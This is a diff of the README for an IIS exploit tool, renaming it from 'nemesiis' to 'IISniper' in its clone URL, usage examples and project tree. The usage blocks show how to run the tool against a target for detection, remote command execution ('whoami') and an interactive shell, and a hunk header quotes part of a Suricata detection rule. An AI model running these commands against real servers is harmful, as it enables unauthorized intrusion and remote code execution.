@@ -57,11 +57,11 @@
 
 ```bash
 # Clone the repository
-git clone https://github.com/mitsec/nemesiis.git
-cd nemesiis
+git clone https://github.com/ynsmroztas/IISniper.git
+cd IISniper
 
 # Run against a target
-python3 nemesiis.py -u https://target.com --body --raw -v
+python3 iisniper.py -u https://target.com --body --raw -v
 ```
 
 ---
@@ -72,29 +72,29 @@ python3 nemesiis.py -u https://target.com --body --raw -v
 
 ```bash
 # Body-based detection (recommended)
-python3 nemesiis.py -u https://target.com --body --raw -v
+python3 iisniper.py -u https://target.com --body --raw -v
 
 # Header-based detection
-python3 nemesiis.py -u https://target.com --raw -v
+python3 iisniper.py -u https://target.com --raw -v
 
 # Full scan with all WinSxS paths
-python3 nemesiis.py -u https://target.com --body --raw --scan -v
+python3 iisniper.py -u https://target.com --body --raw --scan -v
 ```
 
 ### Command Execution
 
 ```bash
 # Single command
-python3 nemesiis.py -u https://target.com --body --raw --cmd "whoami"
+python3 iisniper.py -u https://target.com --body --raw --cmd "whoami"
 
 # Interactive shell (if vulnerable)
-python3 nemesiis.py -u https://target.com --body --raw --shell
+python3 iisniper.py -u https://target.com --body --raw --shell
 ```
 
 ### Options
 
 ```
-usage: nemesiis.py [-h] -u URL [--timeout TIMEOUT] [--verify] [--json]
+usage: iisniper.py [-h] -u URL [--timeout TIMEOUT] [--verify] [--json]
                    [--depth DEPTH] [--scan] [--bypass] [-v] [--body] [--raw]
                    [--cmd CMD] [--shell]
 
@@ -234,8 +234,8 @@ alert http any any -> any any (msg:"NemesIIS Exploit Attempt"; \
 ## Project Structure
 
 ```
-nemesiis/
-├── nemesiis.py          # Main exploit tool
+IISniper/
+├── iisniper.py          # Main exploit tool
 ├── README.md            # This file
 ├── banner.jpg           # Repository banner
 ├── logo.jpg             # Project logo
